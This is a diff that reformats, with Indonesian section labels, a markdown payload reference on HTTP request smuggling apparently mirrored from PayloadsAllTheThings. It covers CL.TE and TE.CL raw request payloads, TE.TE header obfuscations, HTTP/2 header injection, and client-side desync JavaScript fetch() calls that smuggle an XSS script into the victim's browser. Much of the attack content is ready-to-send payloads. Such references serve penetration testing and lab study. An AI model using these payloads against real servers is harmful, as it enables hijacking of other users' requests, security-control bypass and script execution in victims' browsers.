@@ -1,44 +1,48 @@
 # Request Smuggling
 
-Source page: https://hexbrainai.com/payloads/Request%20Smuggling
+---
 
-## Overview
+> Kategori: **Network & Infrastructure** · Total Bab: **8** · Sumber: https://hexbrainai.com/payloads/Request%20Smuggling
+
+---
+
+## 1. Overview
 
 > HTTP Request smuggling occurs when multiple "things" process a request, but differ on how they determine where the request starts/ends. This disagreement can be used to interfere with another user's request/response or to bypass security controls. It normally occurs due to prioritising different HTTP headers (Content-Length vs Transfer-Encoding), differences in handling malformed headers (eg whether to ignore headers with unexpected whitespace), due to downgrading requests from a newer protocol, or due to differences in when a partial request has timed out and should be discarded.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Request%20Smuggling/README.md#request-smuggling
 
-## Tools
+---
 
-- bappstore/HTTP Request Smuggler - An extension for Burp Suite designed to help you launch HTTP Request Smuggling attacks
-- defparam/Smuggler - An HTTP Request Smuggling / Desync testing tool written in Python 3
-- dhmosfunk/simple-http-smuggler-generator - This tool is developed for burp suite practitioner certificate exam and HTTP Request Smuggling labs.
+## 2. Tools
 
-Sources:
+- [bappstore/HTTP Request Smuggler](https://portswigger.net/bappstore/aaaa60ef945341e8a450217a54a11646) - An extension for Burp Suite designed to help you launch HTTP Request Smuggling attacks
+- [defparam/Smuggler](https://github.com/defparam/smuggler) - An HTTP Request Smuggling / Desync testing tool written in Python 3
+- [dhmosfunk/simple-http-smuggler-generator](https://github.com/dhmosfunk/simple-http-smuggler-generator) - This tool is developed for burp suite practitioner certificate exam and HTTP Request Smuggling labs.
+
+**Referensi:**
 - https://portswigger.net/bappstore/aaaa60ef945341e8a450217a54a11646
 - https://github.com/defparam/smuggler
 - https://github.com/dhmosfunk/simple-http-smuggler-generator
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Request%20Smuggling/README.md#tools
 
-## Methodology
+---
 
-If you want to exploit HTTP Requests Smuggling manually you will face some problems especially in TE.CL vulnerability you have to calculate the chunk size for the second request(malicious request) as PortSwigger suggests
-Manually fixing the length fields in request smuggling attacks can be tricky.
-.
+## 3. Methodology
 
-Sources:
+If you want to exploit HTTP Requests Smuggling manually you will face some problems especially in TE.CL vulnerability you have to calculate the chunk size for the second request(malicious request) as PortSwigger suggests `Manually fixing the length fields in request smuggling attacks can be tricky.`.
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Request%20Smuggling/README.md#methodology
 
-## Methodology > CL.TE Vulnerabilities
+---
+
+## 4. Methodology > CL.TE Vulnerabilities
 
 > The front-end server uses the Content-Length header and the back-end server uses the Transfer-Encoding header.
 
-powershell
-8 lines
-Copy
-
-```
+```http
 POST / HTTP/1.1
 Host: vulnerable-website.com
 Content-Length: 13
@@ -51,11 +55,7 @@ SMUGGLED
 
 Example:
 
-powershell
-10 lines
-Copy
-
-```
+```http
 POST / HTTP/1.1
 Host: domain.example.com
 Connection: keep-alive
@@ -68,18 +68,16 @@ Transfer-Encoding: chunked
 G
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Request%20Smuggling/README.md#clte-vulnerabilities
 
-## Methodology > TE.CL Vulnerabilities
+---
+
+## 5. Methodology > TE.CL Vulnerabilities
 
 > The front-end server uses the Transfer-Encoding header and the back-end server uses the Content-Length header.
 
-powershell
-8 lines
-Copy
-
-```
+```http
 POST / HTTP/1.1
 Host: vulnerable-website.com
 Content-Length: 3
@@ -92,11 +90,7 @@ SMUGGLED
 
 Example:
 
-powershell
-14 lines
-Copy
-
-```
+```http
 POST / HTTP/1.1
 Host: domain.example.com
 User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/73.0.3683.86
@@ -113,22 +107,18 @@ x=1
 0
 ```
 
-:warning: To send this request using Burp Repeater, you will first need to go to the Repeater menu and ensure that the "Update Content-Length" option is unchecked.You need to include the trailing sequence
-\r\n\r\n
-following the final 0.
+:warning: To send this request using Burp Repeater, you will first need to go to the Repeater menu and ensure that the "Update Content-Length" option is unchecked.You need to include the trailing sequence `\r\n\r\n` following the final 0.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Request%20Smuggling/README.md#tecl-vulnerabilities
 
-## Methodology > TE.TE Vulnerabilities
+---
+
+## 6. Methodology > TE.TE Vulnerabilities
 
 > The front-end and back-end servers both support the Transfer-Encoding header, but one of the servers can be induced not to process it by obfuscating the header in some way.
 
-powershell
-9 lines
-Copy
-
-```
+```powershell
 Transfer-Encoding: xchunked
 Transfer-Encoding : chunked
 Transfer-Encoding: chunked
@@ -140,36 +130,32 @@ Transfer-Encoding
 : chunked
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Request%20Smuggling/README.md#tete-vulnerabilities
 
-## HTTP/2 Request Smuggling
+---
+
+## 7. HTTP/2 Request Smuggling
 
 HTTP/2 request smuggling can occur if a machine converts your HTTP/2 request to HTTP/1.1, and you can smuggle an invalid content-length header, transfer-encoding header or new lines (CRLF) into the translated request. HTTP/2 request smuggling can also occur in a GET request, if you can hide an HTTP/1.1 request inside an HTTP/2 header
 
-ps1
-4 lines
-Copy
-
-```
+```shell
 :method GET
 :path /
 :authority www.example.com
 header ignored\r\n\r\nGET / HTTP/1.1\r\nHost: www.example.com
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Request%20Smuggling/README.md#http2-request-smuggling
 
-## Client-Side Desync
+---
+
+## 8. Client-Side Desync
 
 On some paths, servers don't expect POST requests, and will treat them as simple GET requests, ignoring the payload, eg:
 
-ps1
-6 lines
-Copy
-
-```
+```http
 POST / HTTP/1.1
 Host: www.example.com
 Content-Length: 37
@@ -182,10 +168,7 @@ could be treated as two requests when it should only be one. When the backend se
 
 To exploit this, an attacker can use JavaScript to trigger their victim to send a POST to the vulnerable site:
 
-javascript
-Copy
-
-```
+```javascript
 fetch('https://www.example.com/', {method: 'POST', body: "GET / HTTP/1.1\r\nHost: www.example.com", mode: 'no-cors', credentials: 'include'} )
 ```
 
@@ -195,14 +178,9 @@ This could be used to:
 - get the victim to send an exploit to a site (eg for internal sites the attacker cannot access, or to make it harder to attribute the attack)
 - to get the victim to run arbitrary JavaScript as if it were from the site
 
-Example
-:
+**Example**:
 
-javascript
-8 lines
-Copy
-
-```
+```javascript
 fetch('https://www.example.com/redirect', {
     method: 'POST',
         body: `HEAD /404/ HTTP/1.1\r\nHost: www.example.com\r\n\r\nGET /x?x=<script>alert(1)</script> HTTP/1.1\r\nX: Y`,
@@ -213,31 +191,9 @@ fetch('https://www.example.com/redirect', {
 })
 ```
 
-This script tells the victim browser to send a
-POST
-request to
-www.example.com/redirect
-. That returns a redirect which is blocked by CORS, and causes the browser to execute the catch block, by going to
-www.example.com
-.
+This script tells the victim browser to send a `POST` request to `www.example.com/redirect`. That returns a redirect which is blocked by CORS, and causes the browser to execute the catch block, by going to `www.example.com`.
 
-www.example.com
-now incorrectly processes the
-HEAD
-request in the
-POST
-'s body, instead of the browser's
-GET
-request, and returns 404 not found with a content-length, before replying to the next misinterpreted third (
-GET /x?x=<script>...
-) request and finally the browser's actual
-GET
-request.
-Since the browser only sent one request, it accepts the response to the
-HEAD
-request as the response to its
-GET
-request and interprets the third and fourth responses as the body of the response, and thus executes the attacker's script.
+`www.example.com` now incorrectly processes the `HEAD` request in the `POST`'s body, instead of the browser's `GET` request, and returns 404 not found with a content-length, before replying to the next misinterpreted third (`GET /x?x=<script>...`) request and finally the browser's actual `GET` request. Since the browser only sent one request, it accepts the response to the `HEAD` request as the response to its `GET` request and interprets the third and fourth responses as the body of the response, and thus executes the attacker's script.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Request%20Smuggling/README.md#client-side-desync
